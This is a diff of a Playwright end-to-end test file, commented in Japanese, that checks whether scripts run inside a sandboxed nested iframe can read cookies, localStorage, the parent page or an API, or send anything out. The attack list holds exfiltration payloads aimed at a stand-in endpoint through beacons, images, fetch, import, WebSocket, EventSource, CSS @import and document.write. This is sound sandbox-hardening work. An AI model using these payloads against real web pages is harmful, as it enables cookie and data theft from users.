@@ -69,25 +69,40 @@ ${attackOf(script)}
 
 const run = (page: Page) => page.getByRole("button", { name: "動かす" }).click();
 
+// 枠を何度も作り直すので、間を空けずに確かめる
+const QUICK = { intervals: [20] };
+
+/** 二重の枠の内側 */
+const innerOf = (page: Page) => page.frames().find((frame) => frame.parentFrame()?.parentFrame() === page.mainFrame());
+
 // 選び始め、選ぶ部品が受けるまで待つ
 async function startPicking(page: Page): Promise<Frame> {
   await page.getByRole("button", { name: "要素を選ぶ" }).click();
   await expect(page.getByText("直してほしい所を押してください")).toBeVisible();
-  const inner = () => page.frames().find((frame) => frame.parentFrame()?.parentFrame() === page.mainFrame());
-  await expect.poll(() => inner()?.evaluate(() => document.readyState).catch(() => null)).toBe("complete");
+  const inner = () => innerOf(page);
+  await expect.poll(() => inner()?.evaluate(() => document.readyState).catch(() => null), QUICK).toBe("complete");
   // 読み込めた知らせがフロントに届き、始める合図が枠に戻る
   await page.evaluate(() => new Promise((resolve) => setTimeout(resolve)));
   await inner()!.evaluate(() => new Promise((resolve) => setTimeout(resolve)));
   return inner()!;
 }
 
-// 選んでいる間の枠（docs/nd-factory/element-pick.md の「枠との受け渡し」の表）
-const PICKING: Record<string, (page: Page) => Promise<Frame>> = {
-  "止めたまま選ぶ枠": startPicking,
-  "動かしながら選ぶ枠": async (page) => {
-    await run(page);
-    await expect(page.getByText("動いています")).toBeVisible();
-    return startPicking(page);
+const cancelPicking = (page: Page) => page.getByRole("button", { name: "キャンセル" }).click();
+const stopRunning = (page: Page) => page.getByRole("button", { name: "止める" }).click();
+
+// 選んでいる間の枠（docs/nd-factory/element-pick.md の「枠との受け渡し」の表）。start は選び始めた枠を返し、stop は止めたまま読む枠へ戻す
+const PICKING: Record<string, { start: (page: Page) => Promise<Frame>; stop: (page: Page) => Promise<void> }> = {
+  "止めたまま選ぶ枠": { start: startPicking, stop: cancelPicking },
+  "動かしながら選ぶ枠": {
+    start: async (page) => {
+      await run(page);
+      await expect(page.getByText("動いています")).toBeVisible();
+      return startPicking(page);
+    },
+    stop: async (page) => {
+      await cancelPicking(page);
+      await stopRunning(page);
+    },
   },
 };
 
@@ -143,28 +158,14 @@ const reached = [];
 for (const [name, attempt] of Object.entries(tries)) { try { await attempt(); reached.push(name); } catch {} }
 add("output", { id: "reached", textContent: JSON.stringify(reached) });`;
 
+const READING = "読み取り";
+
 const placeSecret = (page: Page) =>
   page.evaluate((value) => {
     document.cookie = `nd-e2e=${value}`;
     localStorage.setItem("nd-e2e", value);
   }, SECRET);
 
-test("動かした文書から、Cookie・ストレージ・親のページ・API を読めない", async ({ page }) => {
-  // フロントも読み込みの続きと定期の読み直しで API を呼ぶので、呼び出しの件数でなく、枠の中から出た要求だけを見る
-  const fromFrames: string[] = [];
-  page.on("request", (request) => {
-    if (request.url().startsWith("https://api.example.com/") && request.frame() !== page.mainFrame()) fromFrames.push(request.url());
-  });
-  const { live } = await open(page, REACH);
-  await placeSecret(page);
-  await run(page);
-  await expect(live.locator("#reached")).toHaveText("[]");
-  expect(fromFrames).toEqual([]);
-  // 読まれてはならない値が、フロントには確かにある
-  expect(await page.evaluate(() => [document.cookie, localStorage.getItem("nd-e2e")].join())).toContain(SECRET);
-});
-
-// 1 つずつ別の文書で動かす。前の試みで枠が移ると、後の試みが動かない
 const ATTACKS: Record<string, string> = {
   "読み込みと送信": `navigator.sendBeacon(E + "/beacon"); new Image().src = E + "/image"; fetch(E + "/fetch", { mode: "no-cors" }).catch(() => {}); import(E + "/import").catch(() => {});
 try { new WebSocket(E.replace("http", "ws") + "/socket"); } catch {} try { new EventSource(E + "/events"); } catch {}
@@ -186,22 +187,61 @@ add("style", { textContent: "@import url(" + E + "/import.css); body { backgroun
   "文書の書き換え": `document.open(); document.write("<script>location='" + E + "/write'<" + "/script>"); document.close();`,
 };
 
-for (const [name, script] of Object.entries(ATTACKS)) {
-  test(`動かした文書から外へ届かない: ${name}`, async ({ page, context }) => {
-    await open(page, script);
-    const url = page.url();
-    // 試みのスクリプトが動かないまま通らないよう、動き始めた知らせを待つ
-    const ran = page.evaluate(() => new Promise((resolve) => window.addEventListener("message", (event) => event.data === "ran" && resolve(true))));
-    await run(page);
-    expect(await ran).toBe(true);
-    // 届くなら 0.1 秒ほどで来る。何も来ないことは、短い間を置いて見るほかに無い
-    await page.waitForTimeout(700);
-    expect(sink.hits).toEqual([]);
-    expect(context.pages()).toHaveLength(1);
-    expect(page.url()).toBe(url);
-    await expect(page.getByText("動いています")).toBeVisible();
-  });
+// 文書のスクリプトに、名前で選んで動かせる試みを置く。1 つずつ、枠を作り直して動かす。前の試みで枠が移ると、後の試みが動かない
+const attacksOf = () => `window.attacks = {${Object.entries({ ...ATTACKS, [READING]: REACH }).map(([name, script]) => `${JSON.stringify(name)}: () => { ${attackOf(script)} }`).join(",\n")}};`;
+
+/** 試みを 1 つずつ動かし、どれも外へ届かず、窓も URL も変わらないことを見る。startIn は枠を新しくして返し、stop は枠を片付ける */
+async function expectContained(page: Page, startIn: () => Promise<Frame>, attack: (inner: Frame, name: string) => Promise<unknown>, stop: () => Promise<void>): Promise<void> {
+  const url = page.url();
+  for (const name of Object.keys(ATTACKS)) {
+    const inner = await startIn();
+    // 試みのスクリプトが動かないまま通らないよう、動き始めた知らせを待つ。攻めるより先に、受ける用意を済ませる
+    const seen = await page.evaluateHandle(() => {
+      const ran: string[] = [];
+      window.addEventListener("message", (event) => event.data === "ran" && ran.push(event.data));
+      return ran;
+    });
+    // 枠を書き換える試みでは、答えが返らないことがある
+    attack(inner, name).catch(() => {});
+    await expect.poll(() => seen.jsonValue(), { ...QUICK, message: name }).toEqual(["ran"]);
+    // 届くなら 0.1 秒ほどで来る。何も来ないことは、短い間を置いて見るほかに無い。遅れて届いた分も、次の試みと終わりで見つかる
+    await page.waitForTimeout(300);
+    expect(sink.hits, name).toEqual([]);
+    expect(page.context().pages(), name).toHaveLength(1);
+    expect(page.url(), name).toBe(url);
+    await stop();
+  }
+  await page.waitForTimeout(700);
+  expect(sink.hits).toEqual([]);
 }
+
+test("動かした文書から、Cookie・ストレージ・親のページ・API を読めず、どの試みでも外へ届かない", async ({ page }) => {
+  test.setTimeout(60_000);
+  // フロントも読み込みの続きと定期の読み直しで API を呼ぶので、呼び出しの件数でなく、枠の中から出た要求だけを見る
+  const fromFrames: string[] = [];
+  page.on("request", (request) => {
+    if (request.url().startsWith("https://api.example.com/") && request.frame() !== page.mainFrame()) fromFrames.push(request.url());
+  });
+  const { live } = await open(page, "", `<script>${attacksOf()}</script>`);
+  await placeSecret(page);
+  const startIn = async () => {
+    await run(page);
+    await expect.poll(() => innerOf(page)?.evaluate(() => "attacks" in window && document.readyState === "complete").catch(() => false), QUICK).toBe(true);
+    return innerOf(page)!;
+  };
+  const attack = (inner: Frame, name: string) => inner.evaluate((key) => (window as unknown as { attacks: Record<string, () => void> }).attacks[key]!(), name);
+  await attack(await startIn(), READING);
+  await expect(live.locator("#reached")).toHaveText("[]");
+  expect(fromFrames).toEqual([]);
+  // 読まれてはならない値が、フロントには確かにある
+  expect(await page.evaluate(() => [document.cookie, localStorage.getItem("nd-e2e")].join())).toContain(SECRET);
+  await stopRunning(page);
+
+  await expectContained(page, startIn, attack, async () => {
+    await expect(page.getByText("動いています")).toBeVisible();
+    await stopRunning(page);
+  });
+});
 
 test("外の枠が無ければ、枠ごとの移動は外へ届く（上の確かめが届いたものを見つけられる）", async ({ page }) => {
   await open(page, ATTACKS["枠ごとの移動"]!);
@@ -213,37 +253,19 @@ test("外の枠が無ければ、枠ごとの移動は外へ届く（上の確�
   await expect.poll(() => sink.hits.length).toBeGreaterThan(0);
 });
 
-for (const [place, startIn] of Object.entries(PICKING)) {
+for (const [place, { start, stop }] of Object.entries(PICKING)) {
   // 選んでいる間に枠の中でスクリプトが動いたとして、中から攻める。止めたまま選ぶ枠では、CSP が破られた場合に当たる
-  test(`${place}から、Cookie・ストレージ・親のページ・API を読めない`, async ({ page }) => {
+  test(`${place}から、Cookie・ストレージ・親のページ・API を読めず、どの試みでも外へ届かない`, async ({ page }) => {
+    test.setTimeout(60_000);
     const { live } = await open(page, "");
     await placeSecret(page);
-    const inner = await startIn(page);
-    await inner.evaluate(attackOf(REACH));
+    await (await start(page)).evaluate(attackOf(REACH));
     await expect(live.locator("#reached")).toHaveText("[]");
-  });
+    await stop(page);
 
-  for (const [name, script] of Object.entries(ATTACKS)) {
-    test(`${place}から外へ届かない: ${name}`, async ({ page, context }) => {
-      await open(page, "");
-      const url = page.url();
-      const inner = await startIn(page);
-      // 攻めるより先に、知らせを受ける用意を済ませる
-      const seen = await page.evaluateHandle(() => {
-        const ran: string[] = [];
-        window.addEventListener("message", (event) => event.data === "ran" && ran.push(event.data));
-        return ran;
-      });
-      // 枠を書き換える試みでは、答えが返らないことがある
-      inner.evaluate(attackOf(script)).catch(() => {});
-      await expect.poll(() => seen.jsonValue()).toEqual(["ran"]);
-      await page.waitForTimeout(700);
-      expect(sink.hits).toEqual([]);
-      expect(context.pages()).toHaveLength(1);
-      expect(page.url()).toBe(url);
-      await expect(page.getByRole("button", { name: "キャンセル" })).toBeVisible();
-    });
-  }
+    const attack = (inner: Frame, name: string) => inner.evaluate(attackOf(ATTACKS[name]!));
+    await expectContained(page, () => start(page), attack, () => stop(page));
+  });
 }
 
 // 枠から届いた、選んだ要素の値を控える
